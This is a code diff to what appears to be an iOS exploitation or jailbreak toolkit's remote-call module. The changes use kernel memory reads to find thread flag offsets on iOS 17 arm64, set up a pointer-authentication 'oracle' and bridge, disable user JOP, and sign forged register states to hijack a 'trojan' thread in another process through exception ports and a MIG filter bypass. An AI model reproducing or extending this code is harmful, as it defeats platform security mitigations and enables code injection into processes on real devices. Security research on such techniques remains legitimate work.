@@ -713,9 +713,85 @@ static void reap_dead_port_names_if_needed(const char *reason)
 #define TH_IN_MACH_EXCEPTION_BIT 0x8000U
 #define ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT 0x1U
 
+static uint64_t g_RC_selftestLocalThreadAddr = 0;
+
+static bool rc_thread_has_disabled_user_jop(uint64_t threadAddr)
+{
+    if (!threadAddr || !is_kaddr_valid(threadAddr)) {
+        return false;
+    }
+    if (!terminus_is_active() && gIsPACSupported && !pac_is_local_active() &&
+        threadAddr == g_RC_selftestLocalThreadAddr) {
+        return true;
+    }
+    if (off_thread_machine_flags != 0) {
+        return (kread32(threadAddr + off_thread_machine_flags) & ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT) != 0;
+    }
+    return false;
+}
+
+static bool rc_prepare_ios17_pac_bridge(uint64_t selfThreadAddr, uint64_t targetThreadAddr)
+{
+    if (terminus_is_active() || !gIsPACSupported || pac_is_local_active()) {
+        return true;
+    }
+    if (pac_probe_ios17_disable_jop_bit(selfThreadAddr)) {
+        RC_DIAG("iOS17 arm64 PAC oracle active via pacThread");
+        return true;
+    }
+    if (off_thread_machine_flags != 0) {
+        return true;
+    }
+    if (!is_kaddr_valid(selfThreadAddr) || !is_kaddr_valid(targetThreadAddr) ||
+        off_thread_machine_contextdata < 0x20) {
+        return false;
+    }
+
+    const uint32_t ctx = off_thread_machine_contextdata;
+    uint32_t preferredMatch = 0;
+    uint32_t uniqueMatch = 0;
+    int matchCount = 0;
+    for (uint32_t off = ctx - 0x20U; off < ctx; off += 4U) {
+        if (off == off_thread_machine_contextdata ||
+            off == off_thread_machine_upcb ||
+            off == off_thread_machine_kstackptr ||
+            off == off_thread_machine_rop_pid ||
+            off == off_thread_machine_jop_pid ||
+            off == off_thread_options) {
+            continue;
+        }
+        uint64_t sq = kread64(selfThreadAddr + (off & ~7ULL));
+        uint64_t tq = kread64(targetThreadAddr + (off & ~7ULL));
+        if (is_kaddr_valid(sq) || is_kaddr_valid(tq)) continue;
+        uint32_t sw = kread32(selfThreadAddr + off);
+        uint32_t tw = kread32(targetThreadAddr + off);
+        if ((sw & ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT) != 0 &&
+            (tw & ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT) == 0 &&
+            (sw & ~ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT) == tw) {
+            matchCount++;
+            uniqueMatch = off;
+            if (off == ctx - 8U || off == ctx - 4U) {
+                preferredMatch = off;
+            }
+        }
+    }
+
+    uint32_t chosen = (matchCount == 1) ? uniqueMatch : preferredMatch;
+    if (chosen != 0) {
+        off_thread_machine_flags = chosen;
+        RC_DIAG("iOS17 arm64 machine_flags resolved at 0x%x (matches=%d)", chosen, matchCount);
+        return true;
+    }
+    RC_DIAG("iOS17 arm64 PAC bridge unresolved (ctx=0x%x matches=%d)", ctx, matchCount);
+    return false;
+}
+
 static bool rc_disable_user_jop(uint64_t threadAddr)
 {
-    if (!terminus_is_active() || off_thread_machine_flags == 0) {
+    if (off_thread_machine_flags == 0) {
+        return true;
+    }
+    if (!terminus_is_active() && pac_remote_oracle_ready()) {
         return true;
     }
     if (!threadAddr || !is_kaddr_valid(threadAddr)) {
@@ -1149,7 +1225,7 @@ bool set_exception_port_on_thread(mach_port_t exceptionPort, uint64_t currThread
     uint32_t blockedMtx0 = thread_get_mutex(g_RC_dummyThreadAddr);
     uint32_t blockedMtx4 = kread32(g_RC_dummyThreadAddr + off_thread_mutex_lck_mtx_data + 4);
     uint32_t unlockVal = (dummyOrigMutex != g_RC_selfThreadCtid) ? dummyOrigMutex : 0x40000000U;
-    if (terminus_is_active() && (blockedMtx0 & 0x3fffffffU) == g_RC_selfThreadCtid &&
+    if ((blockedMtx0 & 0x3fffffffU) == g_RC_selfThreadCtid &&
         (blockedMtx0 & 0x40000000U) != 0) {
         unlockVal = blockedMtx0 & 0x40000000U;
     }
@@ -1169,7 +1245,7 @@ bool set_exception_port_on_thread(mach_port_t exceptionPort, uint64_t currThread
 
     int helperExited = 0;
     int wakeWaitedMS = 0;
-    if (terminus_is_active()) {
+    if (off_thread_machine_kstackptr != 0) {
         for (int attempt = 0; attempt < 2 && !helperExited; attempt++) {
             if (attempt > 0) {
                 uint32_t retryMtx0 = thread_get_mutex(g_RC_dummyThreadAddr);
@@ -1196,6 +1272,8 @@ bool set_exception_port_on_thread(mach_port_t exceptionPort, uint64_t currThread
         RC_DIAG("tro-wake ok=%d path=%d mtx=%x->%x->%x m4=%x/%x ctid=%x kr=0x%x exit=%d(%dms)",
                 (int)success, findPath, blockedMtx0, unlockVal, postMtx0,
                 blockedMtx4, postMtx4, g_RC_selfThreadCtid, krWake, helperExited, wakeWaitedMS);
+    } else if (!useMigFilterBypass) {
+        usleep(50000);
     }
 
     if (useMigFilterBypass)
@@ -1209,9 +1287,7 @@ void sign_state(uint64_t signingThread, arm_thread_state64_internal *state, uint
 {
     reap_dead_port_names_if_needed("sign_state");
 
-    if (terminus_is_active() && off_thread_machine_flags != 0 &&
-        is_kaddr_valid(signingThread) &&
-        (kread32(signingThread + off_thread_machine_flags) & ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT) != 0) {
+    if (rc_thread_has_disabled_user_jop(signingThread)) {
         state->__flags = 0;
         if (pc) state->__pc = pc;
         if (lr) state->__lr = lr;
@@ -1768,8 +1844,9 @@ bool restore_trojan_thread(arm_thread_state64_internal *state)
             (unsigned long long)native_strip(state->__pc),
             (unsigned long long)native_strip(state->__lr));
     state->__flags = exc.threadState.__flags;
-    uint64_t restorePC = terminus_is_active() ? native_strip(state->__pc) : state->__pc;
-    uint64_t restoreLR = terminus_is_active() ? native_strip(state->__lr) : state->__lr;
+    bool stripOriginal = rc_thread_has_disabled_user_jop(g_RC_trojanThreadAddr);
+    uint64_t restorePC = stripOriginal ? native_strip(state->__pc) : state->__pc;
+    uint64_t restoreLR = stripOriginal ? native_strip(state->__lr) : state->__lr;
     sign_state(g_RC_trojanThreadAddr, state, restorePC, restoreLR);
     rc_prepare_exception_reply(g_RC_trojanThreadAddr);
     reply_with_state(&exc, state);
@@ -1845,8 +1922,9 @@ static bool rc_release_parked_call_thread(int waitTimeoutMS, int pollAttempts)
         }
         arm_thread_state64_internal restore = g_RC_callOriginalState;
         restore.__flags = exc.threadState.__flags;
-        uint64_t restorePC = terminus_is_active() ? native_strip(restore.__pc) : restore.__pc;
-        uint64_t restoreLR = terminus_is_active() ? native_strip(restore.__lr) : restore.__lr;
+        bool stripCall = rc_thread_has_disabled_user_jop(g_RC_trojanThreadAddr);
+        uint64_t restorePC = stripCall ? native_strip(restore.__pc) : restore.__pc;
+        uint64_t restoreLR = stripCall ? native_strip(restore.__lr) : restore.__lr;
         sign_state(g_RC_trojanThreadAddr, &restore, restorePC, restoreLR);
         rc_prepare_exception_reply(g_RC_callThreadAddr);
         reply_with_state(&exc, &restore);
@@ -2811,6 +2889,8 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
     }
     uint64_t currThread = firstThread;
 
+    (void)rc_prepare_ios17_pac_bridge(selfThreadAddr, firstThread);
+
     g_RC_trojanThreadAddr = 0;
 
     if (useMigFilterBypass)
@@ -3521,6 +3601,7 @@ int rc_run_local_self_test(void) {
             uint64_t kth2 = task_get_ipc_port_kobject(selfTask, mt2);
             bool mt2Exited = true;
             bool mt2PortsCleared = true;
+            g_RC_selftestLocalThreadAddr = kth2;
             if (is_kaddr_valid(kth2) && set_exception_port_on_thread(excPort, kth2, false)) {
                 mt2PortsCleared = false;
                 exception_mask_t masksT[EXC_TYPES_COUNT] = {0};
@@ -3655,6 +3736,7 @@ int rc_run_local_self_test(void) {
                 thread_terminate(mt2);
                 pthread_detach(pt2);
             }
+            g_RC_selftestLocalThreadAddr = 0;
         }
     } else {
         RC_DIAG("selftest: dummy setup failed");
